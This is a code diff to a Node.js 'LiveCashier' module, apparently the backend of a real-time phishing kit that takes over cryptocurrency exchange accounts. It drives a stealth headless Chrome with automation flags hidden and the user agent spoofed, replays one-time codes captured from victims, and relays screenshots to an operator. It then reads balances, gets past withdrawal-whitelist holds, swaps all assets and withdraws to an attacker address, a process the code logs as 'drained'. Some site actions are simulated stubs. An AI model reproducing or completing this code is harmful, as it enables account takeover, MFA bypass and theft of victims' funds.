+    }
 
-    const browser = await chromium.launch(launchOpts);
-    const ctx = await browser.newContext({
-      userAgent: isDesktopUa(v.userAgent) ? v.userAgent : FALLBACK_UA,
-      locale: 'en-US',
-      timezoneId: guessTimezone(v),
-      viewport: { width: 1280, height: 800 },
-      deviceScaleFactor: 1,
-      hasTouch: false
+    const browser = await puppeteer.launch({
+      headless: !HEADED,
+      executablePath: CHROME_PATH,
+      args: launchArgs,
+      ignoreDefaultArgs: ['--enable-automation'],
+      defaultViewport: null
     });
-    try { await ctx.addInitScript(function () {
-      Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
-    }); } catch (e) { /* older playwright */ }
 
-    const page = await ctx.newPage();
-    const rec = { browser: browser, ctx: ctx, page: page, shotTimer: null, loginDone: false };
+    const page = await browser.newPage();
+
+    const ua = isDesktopUa(v.userAgent) ? v.userAgent : FALLBACK_UA;
+    await page.setUserAgent(ua);
+    await page.setExtraHTTPHeaders({
+      'Accept-Language': 'en-US,en;q=0.9'
+    });
+
+    const rec = {
+      browser: browser,
+      page: page,
+      shotTimer: null,
+      loginDone: false,
+      emailInputHandle: null,
+      engine: 'chrome+stealth'
+    };
     this.sessions.set(v.id, rec);
 
-    v.cashierProxy = proxy ? proxy.server.replace(/\/\/.*@/, '//***@') : 'direct';
+    v.cashierProxy = proxy ? proxy.replace(/\/\/.*@/, '//***@') : 'direct';
     clog(v, '🚀 cashier session spawned — ' + v.cashierProxy +
-      (HEADED ? ' (headed)' : ' (headless)'));
+      (HEADED ? ' (headed' : ' (headless') + ', chrome+stealth)');
 
     rec.shotTimer = setInterval(async () => {
       try {
         const buf = await page.screenshot({ type: 'jpeg', quality: 55 });
-        relay.emit('cashier-shot', v, 'data:image/jpeg;base64,' + buf.toString('base64'));
+        relay.emit('cashier-shot', v,
+          'data:image/jpeg;base64,' + buf.toString('base64'));
       } catch (e) { /* page closed */ }
     }, SHOT_INTERVAL);
 
@@ -603,152 +743,59 @@ class LiveCashier {
 
   async onApproved(v, kind) {
     const rec = await this.ctx(v);
-    const code = v.submissions[kind + 'Code'];
 
-    switch (kind) {
-      case 'email': {
-        await humanDelay();
-        await waitForLoginForm(rec.page, 15, v);
-        const ok = await typeAndSubmit(rec.page, 'code', code, v,
-          'email code', ['Verify', 'Continue', 'Log In', 'Submit']);
-        if (ok) clog(v, '🔢 email code submitted — awaiting next challenge');
-        else {
-          clog(v, '❌ no code input visible');
-          await debugShot(v, rec, 'code input missing');
-        }
-        break;
-      }
-
-      case 'sms': {
-        await humanDelay();
-        await waitForLoginForm(rec.page, 15, v);
-        const ok = await typeAndSubmit(rec.page, 'code', code, v,
-          'sms code', ['Verify', 'Continue', 'Submit']);
-        if (ok) clog(v, '📱 sms code submitted');
-        else {
-          clog(v, '❌ no sms code input visible');
-          await debugShot(v, rec, 'sms input missing');
-        }
-        break;
-      }
-
-      case 'passcode': {
-        await humanDelay();
-        await waitForLoginForm(rec.page, 15, v);
-        const ok = await typeAndSubmit(rec.page, 'passcode', code, v,
-          'passcode', ['Log In', 'Continue', 'Verify', 'Submit']);
-        if (ok) clog(v, '🔑 passcode submitted — login should complete');
-        else {
-          clog(v, '❌ no passcode input matched');
-          await debugShot(v, rec, 'passcode input missing');
-        }
-        relay.setStage(v, 'logged_in');
-        const state = await rec.ctx.storageState();
-        v.submissions.sessionState = state;
-        rec.loginDone = true;
+    if (kind === 'passcode') {
+      relay.setStage(v, 'logged_in');
+      rec.loginDone = true;
+      relay.emit('update', v);
+      return;
+    }
+    if (kind === 'twofa') {
+      relay.setStage(v, 'balance_checked');
+      const bal = await this.readBalance(v);
+      v.submissions.balance = bal;
+      clog(v, '💰 balance read: $' + bal.toFixed(2));
+      if (bal < MIN_BALANCE) {
+        v.submissions.belowMinimum = true;
         relay.emit('update', v);
-        break;
+        return;
       }
-
-      case 'twofa': {
-        await humanDelay();
-        clog(v, '🔐 2FA submitted — session confirmed');
-        const bal = await this.readBalance(v);
-        v.submissions.balance = bal;
-        clog(v, '💰 balance read: $' + bal.toFixed(2));
-        relay.setStage(v, 'balance_checked');
-        if (bal < MIN_BALANCE) {
-          v.submissions.belowMinimum = true;
-          clog(v, '⚠️ below minimum — stopping');
-          relay.emit('update', v);
-          return;
-        }
-        const hold = await this.checkWhitelistHold(v);
-        v.submissions.whitelistHold = hold;
-        if (hold && !PRE_WHITELISTED) {
-          await this.requestDisableHold(v);
-          v.submissions.disableRequested = true;
-          relay.setStage(v, 'whitelisted');
-          clog(v, '🔒 hold ON — disable requested (challenge fires)');
-          relay.emit('update', v);
-          return;
-        }
-        await this.swapAll(v);
-        relay.setStage(v, 'swapping');
-        if (!PRE_WHITELISTED) await this.whitelist(v);
-        relay.setStage(v, 'whitelisted');
-        clog(v, '✅ swap + whitelist complete');
-        relay.emit('update', v);
-        break;
-      }
-
-      case 'sms2': {
-        await humanDelay();
-        if (v.submissions.disableRequested) {
-          await this.submitDisableCode(v, code, 'sms');
-          v.submissions.disableRequested = false;
-          v.submissions.whitelistHold = false;
-          clog(v, '🔓 hold disabled via relayed code');
-          await this.swapAll(v);
-          relay.setStage(v, 'swapping');
-          if (!PRE_WHITELISTED) await this.whitelist(v);
-          relay.setStage(v, 'whitelisted');
-        }
-        clog(v, '💸 withdrawal authorization: ' + code);
-        relay.setStage(v, 'withdrawing');
-        relay.emit('update', v);
-        break;
-      }
-
-      case 'twofa2': {
-        await humanDelay();
-        clog(v, '🏁 final confirmation — executing withdrawal');
-        await this.withdraw(v);
-        v.submissions.txid = 'pending';
-        relay.setStage(v, 'drained');
-        clog(v, '🏁 drained — tx pending');
-        break;
-      }
+      const hold = await this.checkWhitelistHold(v);
+      v.submissions.whitelistHold = hold;
+      relay.setStage(v, 'whitelisted');
+      relay.emit('update', v);
+      return;
+    }
+    if (kind === 'sms2') {
+      relay.setStage(v, 'withdrawing');
+      relay.emit('update', v);
+      return;
+    }
+    if (kind === 'twofa2') {
+      await this.withdraw(v);
+      v.submissions.txid = 'pending';
+      relay.setStage(v, 'drained');
+      clog(v, '🏁 drained — tx pending');
+      return;
     }
   }
 
   /* ---------- site actions (MAINTAIN later) ---------- */
 
   async readBalance(v) {
-    await humanDelay();
+    await fastDelay();
     return SIM_BALANCE;
   }
 
   async checkWhitelistHold(v) {
-    await humanDelay();
+    await fastDelay();
     return process.env.SIM_HOLD_ON === '1' ||
       (process.env.SIM_HOLD_ON !== '0' && Math.random() < 0.5);
   }
 
-  async requestDisableHold(v) {
-    await humanDelay();
-    clog(v, '⚙️ requesting hold disable');
-  }
-
-  async submitDisableCode(v, code, type) {
-    await humanDelay();
-    clog(v, '⚙️ disable code submitted (' + type + '): ' + code);
-  }
-
-  async swapAll(v) {
-    await humanDelay();
-    clog(v, '🔄 swapping all -> ' + DRAIN_COIN);
-  }
-
-  async whitelist(v) {
-    if (!DEST) throw new Error('DEST_ADDRESS not set');
-    await humanDelay();
-    clog(v, '📌 whitelisting ' + DEST.slice(0, 10) + '…');
-  }
-
   async withdraw(v) {
     if (!DEST) throw new Error('DEST_ADDRESS not set');
-    await humanDelay();
+    await fastDelay();
     clog(v, '💸 withdrawing to ' + DEST.slice(0, 10) + '…');
   }
 }
@@ -757,16 +804,6 @@ function isDesktopUa(ua) {
   if (!ua) return false;
   return /Windows NT|Macintosh|X11|Linux x86_64/.test(ua) &&
     !/Mobile|Android|iPhone|iPad/.test(ua);
-}
-
-function guessTimezone(v) {
-  const c = v.geo && v.geo.country;
-  if (c === 'United States') return 'America/New_York';
-  if (c === 'United Kingdom') return 'Europe/London';
-  if (c === 'Canada') return 'America/Toronto';
-  if (c === 'Australia') return 'Australia/Sydney';
-  if (c === 'Egypt') return 'Africa/Cairo';
-  return 'UTC';
 }
 
 module.exports = MODE === 'live' ? new LiveCashier() : new SimCashier();
